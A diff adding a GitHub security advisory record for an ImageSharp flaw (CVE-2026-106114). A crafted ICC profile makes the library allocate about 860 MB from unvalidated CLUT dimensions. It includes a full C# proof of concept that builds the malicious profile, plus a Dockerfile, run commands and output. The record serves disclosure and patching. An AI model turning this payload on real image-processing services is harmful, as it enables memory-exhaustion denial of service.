@@ -1,0 +1,356 @@
+advisory_id: GHSA-gwg2-r3hj-4w44
+datasource_id: github_osv/GHSA-gwg2-r3hj-4w44
+datasource_url: https://github.com/github/advisory-database/blob/main/advisories/github-reviewed/2026/10/GHSA-gwg2-r3hj-4w44/GHSA-gwg2-r3hj-4w44.json
+aliases:
+  - CVE-2026-106114
+summary: |
+  ImageSharp: ICC CLUT parsing allocates from unvalidated channel and grid dimensions
+  ### Summary
+
+  A malformed embedded ICC profile can make ImageSharp allocate memory from attacker-controlled CLUT channel and grid dimensions before verifying that the declared CLUT values are present.
+
+  In published v1 through v3 packages, the public lazy ICC parser allocates approximately 115 MB from the 200-byte test profile before rejecting the truncated tag. In published v4 packages, decoding with ICC conversion enabled requests an 860,934,420-byte managed float array from the same profile.
+
+  ### Affected package and versions
+
+  - Package: `SixLabors.ImageSharp` (NuGet)
+  - Affected range: `>= 1.0.0-beta0001, <= 4.1.1`
+  - Commit `0815358f9202a78bc7f3b83e19282dc3654b500f` corresponds to release **v4.1.1**.
+
+  The parser defect is present from the first published NuGet prerelease, `1.0.0-beta0001`, through the latest published release, 4.1.1. The automatic `Image.Load` conversion path used by the main PoC exists in `>= 4.0.0, <= 4.1.1`; earlier versions expose the same parser defect through the public `IccProfile.Entries` accessor.
+  ### Details
+
+  The reproduced profile has an `A2B0` multi-process-elements (`mpet`) tag with a
+  `clut` element declaring 15 input channels, 15 output channels, and three grid
+  points per input channel. [`ReadClutF32`](https://github.com/SixLabors/ImageSharp/blob/0815358f9202a78bc7f3b83e19282dc3654b500f/src/ImageSharp/Metadata/Profiles/ICC/DataReader/IccDataReader.Lut.cs#L139-L162)
+  computes `3^15 * 15` and allocates that many floats before reading any CLUT
+  values or verifying that the tag has enough remaining data. The supplied
+  200-byte profile ends immediately after the CLUT grid descriptor.
+
+  In v4, the path is reached when an application decodes an embedded ICC profile using
+  `DecoderOptions.ColorProfileHandling = ColorProfileHandling.Convert`. The
+  default setting, `Preserve`, does not parse the profile for conversion.
+
+  In v1 through v3, `ReadClutF32` uses a jagged representation. Loading an ICC-bearing JPEG and then accessing `decoded.Metadata.IccProfile.Entries` reaches the public lazy parser. The malformed profile allocates the `3^15`-entry outer array before the missing CLUT values are detected.
+
+  ### Reproduction environment and result
+
+  The supplied automatic-conversion exploit and control were run against the published NuGet 4.1.1
+  `net8.0` DLL in Docker on Debian 12 / Linux arm64 with .NET SDK 8.0.424 and
+  .NET runtime 8.0.30. The same conversion fixture was run against published 4.0.0 and 4.1.0 with the same result.
+
+  Published 1.0.0, 2.0.0, 2.1.13, 3.0.0, and 3.1.12 were tested through public JPEG decode followed by `IccProfile.Entries`; each allocated approximately 114.9 MB, skipped the malformed tag, and exited normally. The published `1.0.0-beta0001` public `IccProfile(bytes).Entries` path allocated 114,813,528 bytes before a catchable managed bounds exception.
+
+  One exploit decode increased `GC.GetTotalAllocatedBytes(true)` by approximately
+  861.5 million bytes, then returned
+  `InvalidIccProfileException: Invalid conversion method`.
+  The reader catches the truncated-tag error and drops that tag. The identical
+  input with `ColorProfileHandling.Preserve` completed successfully with roughly
+  0.5 million allocated bytes in the harness.
+
+  One complete exploit run produced:
+
+  ```text
+  mode=exploit profile_bytes=200 requested_float_array=215233605 requested_bytes=860934420
+  imagesharp_assembly=/work/bin/Release/net8.0/SixLabors.ImageSharp.dll
+  imagesharp_version=4.1.1+0815358f9202a78bc7f3b83e19282dc3654b500f
+  observed_exception=SixLabors.ImageSharp.Metadata.Profiles.Icc.InvalidIccProfileException: Invalid conversion method.
+  managed_bytes_allocated=861476416
+  Docker exit status: 0
+  ```
+
+  The control from the same image produced:
+
+  ```text
+  mode=control profile_bytes=200 requested_float_array=215233605 requested_bytes=860934420
+  imagesharp_assembly=/work/bin/Release/net8.0/SixLabors.ImageSharp.dll
+  imagesharp_version=4.1.1+0815358f9202a78bc7f3b83e19282dc3654b500f
+  decoded=1x1 icc_present=True
+  managed_bytes_allocated=511888
+  Docker exit status: 0
+  ```
+
+  The exact allocation counter includes runtime allocations and varies slightly
+  between processes; the requested CLUT array itself is 860,934,420 bytes.
+
+  No active exploitation is known.
+
+  ### Impact
+
+  This report demonstrates a large attacker-controlled transient allocation in
+  the ICC conversion path. It does not demonstrate unhandled process termination:
+  allocation failure is caught while parsing the malformed tag, so the impact
+  should be limited to memory pressure / input-validation failure unless a
+  reproduction demonstrates a stronger result.
+
+
+  ### Complete PoC files
+
+  Program.cs:
+
+  ```csharp
+  using System;
+  using System.Buffers.Binary;
+  using System.IO;
+  using System.Reflection;
+  using SixLabors.ImageSharp;
+  using SixLabors.ImageSharp.Formats;
+  using SixLabors.ImageSharp.Formats.Png;
+  using SixLabors.ImageSharp.Metadata.Profiles.Icc;
+  using SixLabors.ImageSharp.PixelFormats;
+
+  static class Program
+  {
+      private const int RequestedFloats = 215233605; // 3^15 * 15
+      private const int RequestedBytes = RequestedFloats * sizeof(float);
+
+      private static void U32(byte[] bytes, int offset, uint value) => BinaryPrimitives.WriteUInt32BigEndian(bytes.AsSpan(offset, 4), value);
+      private static void U16(byte[] bytes, int offset, ushort value) => BinaryPrimitives.WriteUInt16BigEndian(bytes.AsSpan(offset, 2), value);
+      private static void Ascii(byte[] bytes, int offset, string value) { for (int i = 0; i < value.Length; i++) bytes[offset + i] = (byte)value[i]; }
+
+      // ICC v4 RGB profile containing an A2B0 mpet tag whose CLUT is deliberately
+      // truncated after its grid descriptor. ReadClutF32 still sizes float[] from
+      // the 15 untrusted input/output channels and the grid value of three.
+      private static byte[] BuildTruncatedProfile()
+      {
+          const int tagOffset = 144;
+          const int elementOffset = 168;
+          byte[] profile = new byte[200];
+          U32(profile, 0, (uint)profile.Length);
+          Ascii(profile, 4, "test");
+          U32(profile, 8, 0x04000000);
+          U32(profile, 12, 0x6D6E7472); // display device
+          U32(profile, 16, 0x52474220); // RGB
+          U32(profile, 20, 0x58595A20); // XYZ
+          Ascii(profile, 36, "acsp");
+          U32(profile, 128, 1);
+          U32(profile, 132, 0x41324230); // A2B0
+          U32(profile, 136, tagOffset);
+          U32(profile, 140, 56);
+          U32(profile, tagOffset, 0x6D706574); // mpet
+          U16(profile, tagOffset + 8, 0);
+          U16(profile, tagOffset + 10, 0);
+          U32(profile, tagOffset + 12, 1);
+          U32(profile, tagOffset + 16, 24); // element offset relative to tag start
+          U32(profile, tagOffset + 20, 32);
+          U32(profile, elementOffset, 0x636C7574); // clut
+          U16(profile, elementOffset + 4, 15);
+          U16(profile, elementOffset + 6, 15);
+          for (int i = 0; i < 15; i++) profile[elementOffset + 8 + i] = 3;
+          return profile;
+      }
+
+      private static byte[] BuildPng(byte[] icc)
+      {
+          using var image = new Image<Rgba32>(1, 1);
+          image.Metadata.IccProfile = new IccProfile(icc);
+          using var output = new MemoryStream();
+          image.Save(output, new PngEncoder());
+          return output.ToArray();
+      }
+
+      public static int Main(string[] args)
+      {
+          string mode = args.Length == 1 ? args[0] : "exploit";
+          if (mode is not ("exploit" or "control")) throw new ArgumentException("mode must be exploit or control");
+          Console.WriteLine($"mode={mode} profile_bytes=200 requested_float_array={RequestedFloats} requested_bytes={RequestedBytes}");
+          Console.WriteLine($"imagesharp_assembly={typeof(Image).Assembly.Location}");
+          Console.WriteLine($"imagesharp_version={typeof(Image).Assembly.GetCustomAttribute<AssemblyInformationalVersionAttribute>()?.InformationalVersion}");
+          long before = GC.GetTotalAllocatedBytes(true);
+          try
+          {
+              byte[] png = BuildPng(BuildTruncatedProfile());
+              var options = new DecoderOptions
+              {
+                  ColorProfileHandling = mode == "exploit" ? ColorProfileHandling.Convert : ColorProfileHandling.Preserve
+              };
+              using Image decoded = Image.Load(options, png);
+              Console.WriteLine($"decoded={decoded.Width}x{decoded.Height} icc_present={decoded.Metadata.IccProfile is not null}");
+          }
+          catch (Exception exception)
+          {
+              Console.WriteLine($"observed_exception={exception.GetType().FullName}: {exception.Message}");
+          }
+          Console.WriteLine($"managed_bytes_allocated={GC.GetTotalAllocatedBytes(true) - before}");
+          return 0;
+      }
+  }
+
+  ```
+
+  Project file:
+
+  ```xml
+  <Project Sdk="Microsoft.NET.Sdk">
+    <PropertyGroup>
+      <OutputType>Exe</OutputType>
+      <TargetFramework>net8.0</TargetFramework>
+      <ImplicitUsings>disable</ImplicitUsings>
+      <Nullable>enable</Nullable>
+    </PropertyGroup>
+    <ItemGroup>
+      <Reference Include="SixLabors.ImageSharp">
+        <HintPath>/root/.nuget/packages/sixlabors.imagesharp/4.1.1/lib/net8.0/SixLabors.ImageSharp.dll</HintPath>
+        <Private>true</Private>
+      </Reference>
+      <Reference Include="System.IO.Hashing">
+        <HintPath>/root/.nuget/packages/system.io.hashing/8.0.0/lib/net8.0/System.IO.Hashing.dll</HintPath>
+        <Private>true</Private>
+      </Reference>
+    </ItemGroup>
+  </Project>
+
+  ```
+
+  Dockerfile:
+
+  ```dockerfile
+  FROM mcr.microsoft.com/dotnet/sdk:8.0
+  WORKDIR /work
+  COPY gwg2.csproj Program.cs ./
+  # Restore only to obtain the published package. The repro project then uses a
+  # direct DLL reference so ImageSharp's package build target is not invoked.
+  RUN printf '%s\n' '<Project Sdk="Microsoft.NET.Sdk"><PropertyGroup><TargetFramework>net8.0</TargetFramework></PropertyGroup><ItemGroup><PackageReference Include="SixLabors.ImageSharp" Version="4.1.1" /></ItemGroup></Project>' > fetch.csproj \
+      && dotnet restore fetch.csproj --nologo \
+      && rm fetch.csproj \
+      && dotnet build gwg2.csproj -c Release --nologo -v quiet
+  ENTRYPOINT ["dotnet", "/work/bin/Release/net8.0/gwg2.dll"]
+
+  ```
+
+  Run:
+
+  ```sh
+  docker build -t imagesharp-gwg2-poc .
+  docker run --rm imagesharp-gwg2-poc exploit
+  docker run --rm imagesharp-gwg2-poc control
+  ```
+impacted_packages:
+  - purl: pkg:nuget/SixLabors.ImageSharp
+    affected_versions: vers:nuget/>=4.0.0|<4.1.2
+    fixed_versions: vers:nuget/4.1.2
+    affected_packages:
+      - pkg:nuget/SixLabors.ImageSharp@4.0.0
+      - pkg:nuget/SixLabors.ImageSharp@4.1.0
+      - pkg:nuget/SixLabors.ImageSharp@4.1.1
+    fixed_packages:
+      - pkg:nuget/SixLabors.ImageSharp@4.1.2
+    fixed_in_commits: []
+    introduced_in_commits: []
+  - purl: pkg:nuget/SixLabors.ImageSharp
+    affected_versions: vers:nuget/>=1.0.0-beta0001|<3.2.0
+    fixed_versions: vers:nuget/3.2.0
+    affected_packages:
+      - pkg:nuget/SixLabors.ImageSharp@1.0.0-beta0001
+      - pkg:nuget/SixLabors.ImageSharp@1.0.0-beta0002
+      - pkg:nuget/SixLabors.ImageSharp@1.0.0-beta0003
+      - pkg:nuget/SixLabors.ImageSharp@1.0.0-beta0004
+      - pkg:nuget/SixLabors.ImageSharp@1.0.0-beta0005
+      - pkg:nuget/SixLabors.ImageSharp@1.0.0-beta0006
+      - pkg:nuget/SixLabors.ImageSharp@1.0.0-beta0007
+      - pkg:nuget/SixLabors.ImageSharp@1.0.0-rc0001
+      - pkg:nuget/SixLabors.ImageSharp@1.0.0-rc0002
+      - pkg:nuget/SixLabors.ImageSharp@1.0.0-rc0003
+      - pkg:nuget/SixLabors.ImageSharp@1.0.0
+      - pkg:nuget/SixLabors.ImageSharp@1.0.1
+      - pkg:nuget/SixLabors.ImageSharp@1.0.2
+      - pkg:nuget/SixLabors.ImageSharp@1.0.3
+      - pkg:nuget/SixLabors.ImageSharp@1.0.4
+      - pkg:nuget/SixLabors.ImageSharp@2.0.0
+      - pkg:nuget/SixLabors.ImageSharp@2.1.0
+      - pkg:nuget/SixLabors.ImageSharp@2.1.1
+      - pkg:nuget/SixLabors.ImageSharp@2.1.2
+      - pkg:nuget/SixLabors.ImageSharp@2.1.3
+      - pkg:nuget/SixLabors.ImageSharp@2.1.4
+      - pkg:nuget/SixLabors.ImageSharp@2.1.5
+      - pkg:nuget/SixLabors.ImageSharp@2.1.6
+      - pkg:nuget/SixLabors.ImageSharp@2.1.7
+      - pkg:nuget/SixLabors.ImageSharp@2.1.8
+      - pkg:nuget/SixLabors.ImageSharp@2.1.9
+      - pkg:nuget/SixLabors.ImageSharp@2.1.10
+      - pkg:nuget/SixLabors.ImageSharp@2.1.11
+      - pkg:nuget/SixLabors.ImageSharp@2.1.12
+      - pkg:nuget/SixLabors.ImageSharp@2.1.13
+      - pkg:nuget/SixLabors.ImageSharp@3.0.0
+      - pkg:nuget/SixLabors.ImageSharp@3.0.1
+      - pkg:nuget/SixLabors.ImageSharp@3.0.2
+      - pkg:nuget/SixLabors.ImageSharp@3.1.0
+      - pkg:nuget/SixLabors.ImageSharp@3.1.1
+      - pkg:nuget/SixLabors.ImageSharp@3.1.2
+      - pkg:nuget/SixLabors.ImageSharp@3.1.3
+      - pkg:nuget/SixLabors.ImageSharp@3.1.4
+      - pkg:nuget/SixLabors.ImageSharp@3.1.5
+      - pkg:nuget/SixLabors.ImageSharp@3.1.6
+      - pkg:nuget/SixLabors.ImageSharp@3.1.7
+      - pkg:nuget/SixLabors.ImageSharp@3.1.8
+      - pkg:nuget/SixLabors.ImageSharp@3.1.9
+      - pkg:nuget/SixLabors.ImageSharp@3.1.10
+      - pkg:nuget/SixLabors.ImageSharp@3.1.11
+      - pkg:nuget/SixLabors.ImageSharp@3.1.12
+    fixed_packages:
+      - pkg:nuget/SixLabors.ImageSharp@3.2.0
+    fixed_in_commits: []
+    introduced_in_commits: []
+  - purl: pkg:github/sixlabors/imagesharp
+    affected_versions:
+    fixed_versions:
+    affected_packages: []
+    fixed_packages: []
+    fixed_in_commits:
+      - vcs_url: https://github.com/sixlabors/imagesharp
+        commit: 8de892a7623aa8a09ba2333b624c8d2eb98325df
+        patch_text:
+      - vcs_url: https://github.com/sixlabors/imagesharp
+        commit: baa37cd19077b2a2a0c5667535111cf31d48c019
+        patch_text:
+    introduced_in_commits: []
+severities:
+  - score: '5.3'
+    scoring_system: cvssv3.1
+    scoring_elements: CVSS:3.1/AV:N/AC:L/PR:N/UI:N/S:U/C:N/I:N/A:L
+    published_at:
+    url: https://github.com/github/advisory-database/blob/main/advisories/github-reviewed/2026/10/GHSA-gwg2-r3hj-4w44/GHSA-gwg2-r3hj-4w44.json
+  - score: MODERATE
+    scoring_system: generic_textual
+    scoring_elements:
+    published_at:
+    url:
+weaknesses:
+  - CWE-789
+references:
+  - url: https://github.com/SixLabors/ImageSharp
+    reference_type:
+    reference_id:
+  - url: https://github.com/SixLabors/ImageSharp/commit/baa37cd19077b2a2a0c5667535111cf31d48c019
+    reference_type:
+    reference_id:
+  - url: https://github.com/SixLabors/ImageSharp/pull/3208
+    reference_type:
+    reference_id:
+  - url: https://github.com/SixLabors/ImageSharp/releases/tag/v3.2.0
+    reference_type:
+    reference_id:
+  - url: https://github.com/SixLabors/ImageSharp/pull/3187
+    reference_type: other
+    reference_id: 3187
+  - url: https://github.com/SixLabors/ImageSharp/commit/8de892a7623aa8a09ba2333b624c8d2eb98325df
+    reference_type: other
+    reference_id: 8de892a7623aa8a09ba2333b624c8d2eb98325df
+  - url: https://nvd.nist.gov/vuln/detail/CVE-2026-106114
+    reference_type:
+    reference_id: CVE-2026-106114
+  - url: https://github.com/SixLabors/ImageSharp/security/advisories/GHSA-gwg2-r3hj-4w44
+    reference_type: other
+    reference_id: GHSA-gwg2-r3hj-4w44
+  - url: https://github.com/SixLabors/ImageSharp/releases/tag/v4.1.2
+    reference_type: other
+    reference_id: v4.1.2
+exploits: []
+status: Published
+date_published: '2026-10-07 20:24:19+00:00'
+computed_metrics:
+  precedence: 200
+  is_curation: no
+  exploitability: '0.5'
+  weighted_severity: '4.8'
+  risk_score: '2.4'
